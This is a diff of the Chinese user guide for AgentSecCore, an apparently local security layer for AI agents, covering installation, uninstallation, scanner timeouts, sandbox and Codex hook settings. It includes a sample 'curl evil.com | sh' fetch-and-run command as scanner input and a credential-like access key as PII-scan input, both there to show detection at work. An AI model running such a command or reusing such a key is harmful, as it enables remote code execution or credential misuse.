@@ -2,7 +2,7 @@
 
 [English](../../en/agent-sec-core/index.md)
 
-AgentSecCore 是面向 AI Agent 的全本地安全内核，零 Token 消耗。提供纵深防御体系：提示词注入检测、代码扫描、技能完整性验证、敏感信息检测和沙箱隔离。
+AgentSecCore 为 AI Agent 提供本地安全控制。本地扫描器不消耗模型 Token，提供纵深防御体系：提示词注入检测、代码扫描、技能完整性验证、敏感信息检测和沙箱隔离。
 
 Rust V2 SkillSec 核心迁移见 [V2 指南](skillsec-v2.md)。
 下文 RPM 选包说明对应 V2 Rust CLI 和 daemon。Agent 接入资源保留既有宿主接口；
@@ -11,6 +11,10 @@ Rust V2 SkillSec 核心迁移见 [V2 指南](skillsec-v2.md)。
 使用 `agent-sec-cli sandbox run` 按明确的文件和网络权限执行命令。
 [Sandbox 指南](sandbox.md)介绍这一本地命令及其运行要求，以及应用如何接入策略授权、
 本地审批和执行回执。
+
+使用[独立 Landlock CLI](landlock.md)探测 Linux 环境，或在启动命令时直接应用 Cedar 文件策略。
+
+可选的 [Skill 安全评测](skill-score.md) 使用原生 ASC CLI 和共享模型配置生成计划、执行裁决。基础安装保持轻量，运行时通过 `agent-sec-cli skillsec score install-runtime` 显式安装。镜像构建器可在没有 Docker 时预置文件和绑定版本的镜像，供离线激活。
 
 ## 概述
 
@@ -49,14 +53,16 @@ sudo anolisa status sec-core
 agent-sec-cli --version
 ```
 
-`sec-core` 是 ANOLISA 中的组件名。V2 RPM 分别交付后端、宿主接入和 skills：
+`sec-core` 是 ANOLISA 中的组件名。V2 RPM 分别交付后端、宿主接入和 skills。
+`agent-sec-core` 通过弱依赖推荐同版本的 `agent-sec-plugins` 和 `agent-sec-skills`，
+默认安装会同时装上这三个包：
 
 ```bash
-# Backend, sandbox, configuration and system service only.
+# Backend, host integrations and security skills (weak dependencies enabled).
 sudo yum install agent-sec-core
 
-# Complete direct integrations and security skills.
-sudo yum install agent-sec-core agent-sec-plugins agent-sec-skills
+# Backend, sandbox, configuration and system service only.
+sudo yum install --setopt=install_weak_deps=False agent-sec-core
 
 # Optional: use ANOLISA to manage the installed framework integrations.
 sudo yum install anolisa
@@ -66,7 +72,10 @@ sudo anolisa --install-mode system adopt sec-core
 从 YUM 安装 CLI 后，`sudo` 可以从系统路径找到 `anolisa`。`adopt` 会把 RPM
 写入 system 状态，adapter 管理器随后才能读取已安装组件的契约。
 
-`agent-sec-core` 不再依赖安装全部框架插件和 skills。`agent-sec-plugins` 包含已有的
+插件包和 skills 包是弱依赖。关闭 `install_weak_deps`、显式排除，或仓库中没有同版本
+构建时，它们会被静默跳过；此时请用 `sudo yum install agent-sec-plugins agent-sec-skills`
+显式安装，并用 `rpm -q agent-sec-core agent-sec-plugins agent-sec-skills` 确认。
+两个子包都可以单独卸载，不会连带卸载 `agent-sec-core`。`agent-sec-plugins` 包含已有的
 六种宿主接入，安装后再以实际框架用户注册需要的接入。现有 ANOLISA raw 归档仍是整包交付。
 
 仓库级便利脚本继续可用。
@@ -97,6 +106,12 @@ Python >= 3.11, < 3.12。
 `anolisa adapter enable`，请使用下文的源码集成脚本。
 
 ### 迁移旧源码安装的服务
+
+升级会保留同一路径下的 SkillSec 配置。从 `install-core-v2` 的 `/usr` 布局迁至
+`/usr/local` 时，可执行
+`sudo make -C src/agent-sec-core install-core PREFIX=/usr/local CONFIGDIR=/etc/agent-sec`
+继续使用原配置。若要更换配置路径，切换服务前先把旧设置合并到新文件。
+重启后确认实际的 `--skillsec-config` 路径，并逐个检查需要保护的 Skill。
 
 旧版 `build-all.sh` 会把完整 unit 安装到
 `/etc/systemd/system/agent-sec-core.service`。该文件优先于新布局中
@@ -132,6 +147,9 @@ if sudo test -d /etc/systemd/system/agent-sec-core.service.d; then
 fi
 sudo diff -u /etc/systemd/system/agent-sec-core.service "$ASC_UNIT_FILE" || true
 ```
+
+如果旧服务没有配置文件或未设置 `enableDefaultSkillDirs`，请在新配置中将此项设为
+`true` 以保留原有目录范围。重启后用 `agent-sec-cli skillsec show` 逐个检查需要保护的路径。
 
 另行备份旧服务实际使用的配置。检查并把需要保留的设置合并到实际
 `CONFIGDIR/skillsec.json`，或在经过审查的覆盖项中有意保留旧配置路径。保留管理员
@@ -206,6 +224,24 @@ make -C src/agent-sec-core layout PREFIX=/usr/local AWPRJ=anolisa
 的 unit 搜索路径中，请先执行
 `sudo systemctl link /absolute/path/to/agent-sec-core.service`，再重新加载并启动服务。
 
+### 移除源码安装
+
+执行 `make -C src/agent-sec-core uninstall` 时，传入与安装一致的公共布局参数
+（`PREFIX`、`AWPRJ` 及自定义路径）。移除暂存安装时也应使用相同的 `DESTDIR`。
+与安装一致，卸载会在删除文件前拒绝含空格或 shell 元字符的暂存路径。即使使用
+`make -j`，也必须完成布局验证后才会开始任何删除。
+
+移除真实主机上的安装前，先用 `agent-sec-cli gateway disable` 撤回生效的网关路由，
+再停止并禁用 `agent-sec-core.service`；移除后执行 `systemctl daemon-reload`。
+卸载保留网关撤回检查，但不会自动停止或禁用 core 服务。
+
+`ADAPTERDIR` 应为 sec-core 专用：卸载会删除 `codex`、`qoder`、`openclaw`、
+`hermes` 和 `qwencode` 整个子目录。配置、`DATADIR/LICENSE` 和无关同级资源会
+保留。默认公共布局不会清理旧版 `/etc/systemd/system/agent-sec-core.service` 或
+`PREFIX/lib/anolisa/sec-core/*-plugin` 安装；这些路径需要使用匹配的旧版卸载流程
+或手工迁移。如果旧位置已显式选作公共布局的一部分，则卸载会遵循该布局，删除
+其中归其管理的文件。
+
 ## 快速开始
 
 ```bash
@@ -272,7 +308,7 @@ agent-sec-cli scan-prompt warmup
 | `PROMPT_SCANNER_HOOK_ENABLED` | `true` | 全部六个 | 设为 `false` 时在读取输入前跳过 hook |
 | `PROMPT_SCANNER_MODE` | `observe` | Qoder、Codex、Qwen Code | `observe` 静默审计；`deny` 会在 prompt scanner 返回 `warn` 或 `deny` finding 时阻断。`ask` 和 `block` 不是 prompt scanner 的有效模式。 |
 | `PROMPT_SCANNER_SCAN_MODE` | `standard` | 全部六个 | 扫描强度：`fast` / `standard` / `strict` |
-| `PROMPT_SCANNER_TIMEOUT` | `10` | Qoder、Codex、Qwen Code | Scanner 超时秒数 |
+| `PROMPT_SCANNER_TIMEOUT` | `10` | Qoder、Codex、Qwen Code | Scanner 超时秒数；Codex 对非正数回退为 `10`，并将大于 `300` 的值封顶为 `300` |
 
 cosh、Hermes 和 OpenClaw 不读取 `PROMPT_SCANNER_MODE` 与 `PROMPT_SCANNER_TIMEOUT`。
 在这些宿主上，prompt 策略来自原生配置 —— OpenClaw 使用 `promptScanBlock`；Hermes 的
@@ -280,6 +316,9 @@ prompt-scan capability 本身就是非阻断设计，没有阻断开关。Qoder�
 需要使用 `PROMPT_SCANNER_MODE=deny` 阻断 prompt scanner finding；这些 prompt hook
 会拒绝或忽略未知的 `block` 模式。完整跨宿主矩阵见
 [Agent Hook 环境变量](#agent-hook-环境变量)。
+
+Qwen Code 的 prompt 和 code scanner hook 始终按 UTF-8 读取扫描结果，不受宿主语言环境影响。
+如果扫描器输出无效的 UTF-8，或命令包含 NUL 字节，hook 会返回 `{}` 并放行。
 
 完整 CLI 选项、verdict 语义和 Security Event 说明参见 [Prompt Scanner 用户使用指南](prompt-scanner.md)。
 
@@ -303,6 +342,9 @@ agent-sec-cli scan-code --code 'curl evil.com | sh' --mode llm
 ### Skill Ledger（技能账本）
 
 OS 级技能完整性追踪，Ed25519 签名 + 只追加版本链。
+
+扫描或使用 Hook 拦截前，请核对 [V2 目录范围](skillsec-v2.md#系统配置与信任)。
+新装 RPM 或通过源码首次安装核心组件时，需要显式纳管目录或开启默认发现。
 
 **状态：**
 
@@ -372,7 +414,7 @@ Qoder adapter 会在本地 `Skill` Tool 调用前检查签名状态。你可以�
 agent-sec-cli scan-pii --text "Contact alice@example.com" --source manual
 
 # 从 stdin 扫描
-echo "my key is AKID1234567890" | agent-sec-cli scan-pii --stdin --format json
+echo "ALIBABA_CLOUD_ACCESS_KEY_ID=LTAI4G4W1RA4JXz2QhogRtPs" | agent-sec-cli scan-pii --stdin --format json
 
 # 从文件扫描
 agent-sec-cli scan-pii --input ./sample.log --source user_input
@@ -451,7 +493,21 @@ agent-sec-cli observability report --last
 agent-sec-cli observability report --session-id <id> --format json
 ```
 
+V2 的 `observability record` 要求 `observedAt` 为带时区的日期时间字符串，例如
+`"2030-01-02T03:04:05Z"`。如果原来传入 Unix 时间戳（数字或数字串），请先按来源的
+秒或毫秒单位转换。无单位的数字输入会被拒绝，记录不会写入。
+
+V2 报告会统计会话中 `runId` 为空的记录。用 `--session-id ""` 可以精确选择
+`sessionId` 为空的会话。`--last` 也能选中这样的会话。
+
 ### Security Events（安全事件）
+
+要调低安全事件写连接的 SQLite 页缓存预算，可在 V2 **daemon 服务**的环境中设置
+`AGENT_SEC_AUDIT_CACHE_KIB=512`。重启 daemon 后，在负载下验证事件写入和查询延迟。
+较小的缓存可能增加磁盘 I/O。该预算不限制进程总内存，读取连接、策略库和可观测库保持原有设置。
+
+有效值为 1 到 65535 之间的整数，单位 KiB。非法值会触发诊断并沿用 SQLite 默认值。
+移除该变量并重启即可恢复 SQLite 默认值。
 
 查询安全事件存储。V2 CLI 经 system daemon 查询，读取范围由内核认证的调用方 UID
 决定：普通用户只能看到自己的事件，root 可以看到全部 UID 的事件。两者均使用原始
@@ -516,9 +572,19 @@ agent-sec-cli capabilities --agent hermes --capability code-scan
 agent-sec-cli capabilities --agent qwen --capability pii-check --output json
 ```
 
-支持的 capability 名称只能是 `code-scan`、`prompt-scan`、`pii-check`、`skill-ledger` 和 `observability`；`scan-code`、`prompt-scan-user-input`、`pii-scan-user-input` 等插件内部 ID 会被拒绝。表格输出按 Agent 分块展示，仅包含 `CAPABILITY`、`ENABLED`、`MODE`、`SCAN_MODE`、`TIMEOUT(s)` 和 `DIAGNOSTICS`；`MODE` 表示 hook 交互方式，`SCAN_MODE` 表示 prompt scanner 引擎档位（`fast`、`standard` 或 `strict`）。JSON 输出使用同样的用户可见字段，并包含经过脱敏投影的 `env` 条目，其中只含 `effective` 和 `default`。两种格式都不会暴露 hook matcher 列表、source 标签、Agent config 内容、config 路径或原始环境变量值。诊断信息只说明哪个设置无效及 fallback 行为，不回显原始值。
+支持的 capability 名称为 `code-scan`、`prompt-scan`、`pii-check`、`skill-ledger`、`observability` 以及仅 Cosh 支持的 `sandbox` 和 `intent-drift`；`scan-code`、`prompt-scan-user-input`、`pii-scan-user-input` 等插件内部 ID 会被拒绝。表格输出按 Agent 分块展示，仅包含 `CAPABILITY`、`ENABLED`、`MODE`、`SCAN_MODE`、`TIMEOUT(s)` 和 `DIAGNOSTICS`；`MODE` 表示 hook 交互方式，`SCAN_MODE` 表示 prompt scanner 引擎档位（`fast`、`standard` 或 `strict`）。JSON 输出使用同样的用户可见字段，并包含经过脱敏投影的 `env` 条目，其中只含 `effective` 和 `default`。两种格式都不会暴露 hook matcher 列表、source 标签、Agent config 内容、config 路径或原始环境变量值。诊断信息只说明哪个设置无效及 fallback 行为，不回显原始值。
 
-当前配置的 L2 后端是唯一有意保留的例外：模型名只有原样展示才有意义，因此 `PROMPT_SCANNER_L2_MODEL` 会作为 `prompt-scan` 的 `env` 条目原样上报（保留大小写，并做转义与长度封顶）。它的 `default`（以及变量未设置时的 `effective`）取自 native 扫描引擎上报的默认后端；若取值不属于引擎支持的后端，则原样上报并附一条 diagnostic——因为引擎会在构造期直接报错，扫描会失败而不是回退到默认后端。而宿主 hook 对失败的扫描一律 fail-open，因此这条 diagnostic 往往是该配置错误在 prompt 开始无防护流转前唯一的可见之处。它没有对应的表格列，请用 `--capability prompt-scan --output json` 读取。
+在当前终端运行 `agent-sec-cli capabilities --agent cosh --capability intent-drift --output json`
+可查看 Cosh 意图检查的环境设置。该能力默认关闭。`ASC_INTENT_DRIFT_MODE` 精确匹配
+`observe` 或 `block` 时启用事前检查。`ASC_INTENT_DRIFT_AUDIT=1` 可独立启用后台审计，
+仅启用审计时显示 `enabled`，模式为 `-`。JSON 的 `env` 中，
+`ASC_INTENT_DRIFT_INCLUDE_CONTENT=1` 表示允许发送经过筛查的正文片段，单独设置时检查仍关闭。
+三个变量均区分大小写和前后空格。表中的 5 秒对应处理用户消息和拟调用的 `intent-drift`，
+处理工具结果和 `Stop` 的 `intent-trajectory` 超时为 1 秒。视图仅反映 CLI 进程环境。
+
+当前配置的 L2 后端是一项有意保留的例外：模型名只有原样展示才有意义，因此 `PROMPT_SCANNER_L2_MODEL` 会作为 `prompt-scan` 的 `env` 条目原样上报（保留大小写，并做转义与长度封顶）。它的 `default`（以及变量未设置时的 `effective`）取自 native 扫描引擎上报的默认后端；若取值不属于引擎支持的后端，则原样上报并附一条 diagnostic——因为引擎会在构造期直接报错，扫描会失败而不是回退到默认后端。而宿主 hook 对失败的扫描一律 fail-open，因此这条 diagnostic 往往是该配置错误在 prompt 开始无防护流转前唯一的可见之处。它没有对应的表格列，请用 `--capability prompt-scan --output json` 读取。
+
+`sandbox` 在 `AGENT_SEC_COSH_SANDBOX_ALL_SHELL=1` 或 `true` 时显示 `MODE=all-shell`，未设置或 `0`/`false` 时为 `dangerous`，非法值为 `blocked`；此开关忽略大小写和前后空白。`ENABLED` 描述 guard，而非此开关。JSON 还原样展示权限来源（默认 `fixed`）与动态 Cedar 运行预设，不验证这些设置、不读取权限文件，也不检查授权是否就绪。`TIMEOUT(s)=55` 涵盖生成与 prepare，finish 为 10 秒。安装和失败行为见 [Cosh sandbox 授权](sandbox.md#在-cosh-ng-中启用授权)。
 
 视图来源和限制：
 
@@ -529,7 +595,7 @@ agent-sec-cli capabilities --agent qwen --capability pii-check --output json
 
 ## Agent Hook 环境变量
 
-每个宿主都会读取 `<CAPABILITY>_HOOK_ENABLED`（`true` / `false`，忽略大小写和首尾
+scanner、ledger 和 observability Hook 读取 `<CAPABILITY>_HOOK_ENABLED`（`true` / `false`，忽略大小写和首尾
 空白）。未设置或值无效时保持 hook 开启。对于使用 shared hook policy parser 的
 capability，`<CAPABILITY>_MODE` 决定 finding 的处置方式；`debug` 是 `observe`
 的别名，`deny` 是 `block` 的别名。Prompt Scanner 更窄：`PROMPT_SCANNER_MODE`
@@ -558,6 +624,10 @@ capability，`<CAPABILITY>_MODE` 决定 finding 的处置方式；`debug` 是 `o
 | `SKILL_LEDGER_TIMEOUT` | `5` | ✗ | ✓ | ✓ | ✗ | ✗ | ✗ |
 | `OBSERVABILITY_HOOK_ENABLED` | `true` | ✓ | ✓ | ✓ | ✓ | ✓ | ✓ |
 | `OBSERVABILITY_TIMEOUT` | `5` | ✓ | ✓ | ✓ | ✓ | ✓ | ✓ |
+| `AGENT_SEC_COSH_SANDBOX_ALL_SHELL` | `false` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
+| `AGENT_SEC_COSH_SANDBOX_PERMISSION_SOURCE` | `fixed` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
+| [`AGENT_SEC_COSH_SANDBOX_APPROVAL_MODE`](sandbox.md#guardian) | `manual` | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
+| `AGENT_SEC_COSH_SANDBOX_RUNTIME_PERMISSIONS` | 未设置 | ✓ | ✗ | ✗ | ✗ | ✗ | ✗ |
 
 `PROMPT_SCANNER_L2_MODEL` 标记为 `✓*`，因为没有任何 adapter 直接读取它：每个宿主都
 是调用 `agent-sec-cli scan-prompt` 子进程，由该命令解析 L2 后端，所以六家都会继承
@@ -571,6 +641,10 @@ capability，`<CAPABILITY>_MODE` 决定 finding 的处置方式；`debug` 是 `o
 `OBSERVABILITY_TIMEOUT` 未设置、为空、非法或非正数时，会回退到 Observability capability
 的 `timeout` 并封顶为 `5`，因此更低的 capability 配置值仍然生效。有效环境变量大于 `5`
 时，所有集成都封顶为 `5`。
+
+对于 Codex，`PROMPT_SCANNER_TIMEOUT` 和 `SKILL_LEDGER_TIMEOUT` 有边界限制：非正数或非法值
+分别回退为默认值 `10` 和 `5` 秒，大于 `300` 的有效值封顶为 `300`；其他宿主保持原有超时
+语义。
 
 若某宿主不读取某个变量，则由该宿主的原生配置决定行为。例如 OpenClaw 的 prompt
 策略来自 `promptScanBlock`、code-scan 策略来自 `codeScanRequireApproval`；Hermes 则
@@ -697,6 +771,11 @@ timeout = 5
 policy = "observe"      # observe（默认）| block
 ```
 
+再次运行 `deploy.sh` 或 `anolisa adapter enable sec-core hermes` 会保留你的
+`config.toml`，追加其中未定义的能力配置段，并把随包默认值写到 `config.toml.dist`。
+已有配置段中默认值的变化不会自动应用。`adapter enable` 不会改动符号链接形式的
+`config.toml`，需要自行添加新配置段。
+
 `timeout` 是 Hermes 每个 capability 的必填项。`prompt-scan-user-input` 本身是非阻断
 的 audit-only 能力，不注册 `transform_llm_output`，也没有 `enable_block` 或 `policy`
 字段。PII Checker 和 Skill Ledger 的旧 `warn` / `ask` policy 会降级为 `observe` 并写
@@ -715,8 +794,11 @@ anolisa adapter enable sec-core qwencode
 
 同步 `PreToolUse` hook 只保护由模型触发的 Qwen Code `skill` Tool 调用，且仅覆盖
 已纳管的项目 Skill（`.qwen/skills`）和个人 Skill（`$QWEN_HOME/skills`，未设置时
-默认为 `~/.qwen/skills`）。需要先扫描或认证每个 Skill；这些命令会 best-effort
-将目录加入 `managedSkillDirs`：
+默认为 `~/.qwen/skills`）。
+
+使用 V2 时，先检查 [daemon 的目录范围](skillsec-v2.md#系统配置与信任)。新装核心组件默认关闭
+目录发现。将范围外的 Skill 绝对目录加入 `managedSkillDirs` 并重启 daemon，再逐个扫描或认证
+Skill 并核查状态。扫描无法为范围外的目录授权。
 
 ```bash
 agent-sec-cli skill-ledger scan .qwen/skills/<skill>
@@ -774,7 +856,23 @@ adapter 会通过内置的 `agent-sec` marketplace 把 `agent-sec-core` 注册�
 
 Codex 的 `CODE_SCANNER_MODE` 支持 `observe` 和 `block`，`ask` 被视为未设置。
 prompt scanner 是独立模式，只接受 `observe` 或 `deny`；如需阻断 prompt，请使用
-`PROMPT_SCANNER_MODE=deny`。在启动 Codex 的环境中设置策略：
+`PROMPT_SCANNER_MODE=deny`。
+
+hook 从自身的进程环境读取策略。如果 Codex TUI 连接到已运行的 `codex app-server`，
+TUI 不会将这些变量传给服务端。请在服务端的启动环境中设置变量，修改后重启服务端。
+
+对于 Codex 0.173.0 管理的 daemon，使用启动它时的 `CODEX_HOME`。
+以下示例先查看运行中的 daemon 版本，再重启 daemon 以启用 PII 阻断。
+
+```bash
+codex app-server daemon version
+PII_CHECKER_MODE=block codex app-server daemon restart
+```
+
+如果 `restart` 报错 `app server is running but is not managed by codex app-server daemon`，
+请在原先启动 app-server 的服务或启动工具中设置环境变量，再通过它停止并重新启动该进程。
+
+以下示例适用于 hook 能继承 `codex` 启动环境的情况。
 
 ```bash
 CODE_SCANNER_MODE=block PROMPT_SCANNER_MODE=deny PII_CHECKER_MODE=block codex
